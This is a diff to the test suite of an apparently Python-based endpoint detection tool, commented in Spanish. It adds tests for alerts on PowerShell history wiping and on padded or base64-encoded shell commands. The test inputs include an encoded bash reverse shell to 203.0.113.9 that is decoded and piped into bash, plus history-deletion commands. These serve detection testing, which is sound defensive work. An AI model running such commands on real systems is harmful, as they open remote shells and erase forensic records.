@@ -432,7 +432,10 @@ class EvasionTest(Base):
     @unittest.skipIf(os.name == "nt", "nombres de archivo de Linux")
     def test_carpeta_con_nombre_invalido(self):
         folder = os.path.join(self.tmp.name, "mala\udcff")
-        os.mkdir(folder)
+        try:
+            os.mkdir(folder)
+        except OSError:
+            self.skipTest("este sistema no admite esos nombres")  # macOS
         Path(folder, "a\udcfe.py").write_text(PythonTest.SHELL)
         self.tracker("linux").process({**NO_PROC, "name": "python3", "path": "/usr/bin/python3", "cmd": "python3 a\udcfe.py", "argv": ["python3", "a\udcfe.py"], "cwd": folder, "owner": "usuario"}, 61)
         self.assertIn("PY-001", self.alerts())
@@ -561,6 +564,21 @@ class NoiseTest(Base):
             self.assertIn("/dev/tcp/", json.loads(self.alerts()["NIX-001"]["evidence"])["Fragment"])
             self.assertNotIn(secret, json.dumps([dict(a) for a in self.alerts().values()], default=str))
             self.store.db.execute("DELETE FROM alerts")
+
+    def test_leer_el_historial_no_es_borrarlo(self):
+        shell = r"C:\Program Files\PowerShell\7\pwsh.exe"
+        for tail, wipes in (("Get-Content $h -Tail 30 2>&1", False), ("Remove-Item $h", True), ("'' > $h", True), ("Clear-Content $h", True)):
+            got = self.proc(shell, "pwsh -Command $h='C:\\x\\ConsoleHost_history.txt'; " + tail)
+            self.assertEqual(("PROC-085" in got, "PROC-025" in got), (not wipes, wipes), tail)
+
+    def test_el_relleno_no_oculta_lo_cortado_ni_lo_codificado(self):
+        t = self.tracker("linux")
+        base = {**NO_PROC, "name": "bash", "path": "/usr/bin/bash", "owner": "usuario"}
+        t.process({**base, "cmd": "bash -c" + " " * 90_000, "cut": 40}, 8)  # el recolector no la leyó entera
+        self.assertIn("NIX-035", self.alerts())
+        b64 = base64.b64encode(b"bash -i >& /dev/tcp/203.0.113.9/443 0>&1").decode()
+        t.process({**base, "cmd": "bash -c" + " " * 90_000 + f"echo {b64} | base64 -d | bash"}, 9)
+        self.assertIn("NIX-001", self.alerts())
 
     def test_relleno_que_frena_o_separa(self):
         t = self.tracker("linux")
